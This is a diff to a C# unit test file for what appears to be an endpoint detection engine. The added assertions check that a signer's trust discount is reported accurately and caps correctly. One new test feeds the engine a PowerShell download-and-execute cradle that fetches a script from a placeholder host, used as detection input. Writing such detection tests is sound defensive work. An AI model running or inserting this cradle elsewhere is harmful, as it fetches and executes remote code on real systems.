@@ -78,6 +78,9 @@ public sealed class UndiscountedRuleTests
             Assert.True(snap.VerdictScore >= points,
                 $"{rule} under {profile.Name}: decided on {snap.VerdictScore} after the signer's discount ({string.Join(" | ", snap.Reasons)})");
             Assert.Contains(sim.Verdicts, v => v.Snapshot.Pid == Pid && v.Verdict >= Verdict.Warn);
+            // What the snapshot says was taken off is what was taken off, and never more than the points the rule did not keep.
+            Assert.Equal(snap.Score - snap.VerdictScore, snap.TrustDiscount);
+            Assert.True(snap.TrustDiscount <= Math.Max(0, snap.Score - points), $"{rule}: a discount of {snap.TrustDiscount} on {snap.Score}");
         }
     }
 
@@ -112,6 +115,21 @@ public sealed class UndiscountedRuleTests
         Assert.Equal(Math.Max(snap.Score - 30, 55), snap.VerdictScore);
         Assert.True(snap.VerdictScore > 55, "the extra points still come off by the signer's 30, not by more: " + snap.VerdictScore);
         Assert.Equal(snap.Score - snap.VerdictScore, snap.TrustDiscount);
+        // The discount the snapshot reports is the one actually taken: the signer's 30 at most, and never more than what was
+        // counted beyond the points the cradle kept. The app and /profiles show the verdict score from these two numbers.
+        Assert.Equal(Math.Min(30, snap.Score - 55), snap.TrustDiscount);
+        string json = System.Text.Json.JsonSerializer.Serialize(snap);
+        Assert.Contains($"\"TrustDiscount\":{snap.TrustDiscount}", json);
+        Assert.Contains($"\"VerdictScore\":{snap.VerdictScore}", json);
+
+        // And with the extra points gone the whole discount is not taken: the marked rule's 55 stays, so nothing is taken at all.
+        var only = new Sim(Neutral);
+        Tool(only, "powershell.exe", Ps,
+            "powershell.exe -Command \"IEX (New-Object Net.WebClient).DownloadString('https://example.test/a.ps1')\"");
+        var alone = only.Engine.SnapshotOne(Pid)!;
+        Assert.Equal(55, alone.Score);
+        Assert.Equal(0, alone.TrustDiscount);
+        Assert.Equal(55, alone.VerdictScore);
     }
 
     [Fact]
